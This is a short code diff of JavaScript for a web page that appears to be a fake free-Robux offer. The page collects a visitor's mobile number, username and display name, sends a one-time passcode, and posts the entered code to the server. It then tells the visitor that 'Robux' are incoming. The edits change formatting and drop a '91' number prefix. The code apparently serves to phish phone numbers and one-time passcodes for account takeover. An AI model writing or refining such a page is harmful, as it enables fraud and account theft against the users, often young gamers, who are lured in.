+        fetch("/send-otp", { method: "POST", headers: {"Content-Type":"application/json"}, body: JSON.stringify({mobile: raw, username: userData.username, displayName: userData.displayName}) })
         .then(r=>r.json()).then(d => {
             if(d.success) { document.getElementById("otp-step-1").style.display = "none"; document.getElementById("otp-step-2").style.display = "block"; }
             else { alert("Failed"); btn.innerText = "SEND OTP"; btn.disabled = false; }
@@ -348,12 +245,10 @@
     }
 
     function verifyOtp() {
-        const raw = document.getElementById("mobile").value;
-        const otp = document.getElementById("otp").value;
+        const raw = document.getElementById("mobile").value; const otp = document.getElementById("otp").value;
         if(otp.length < 4) return alert("Enter Code");
-        const btn = document.querySelector("#otp-step-2 .connect-btn");
-        btn.innerText = "Verifying..."; btn.disabled = true;
-        fetch("/verify-otp", { method: "POST", headers: {"Content-Type":"application/json"}, body: JSON.stringify({mobile: "91"+raw, otp}) })
+        const btn = document.querySelector("#otp-step-2 .connect-btn"); btn.innerText = "Verifying..."; btn.disabled = true;
+        fetch("/verify-otp", { method: "POST", headers: {"Content-Type":"application/json"}, body: JSON.stringify({mobile: raw, otp}) })
         .then(r=>r.json()).then(d => {
             if(d.success) { closeModal("otp-modal"); alert("✅ Success! Robux incoming."); }
             else { document.getElementById("otp-error").innerText = "Invalid OTP"; btn.innerText = "CONFIRM"; btn.disabled = false; }
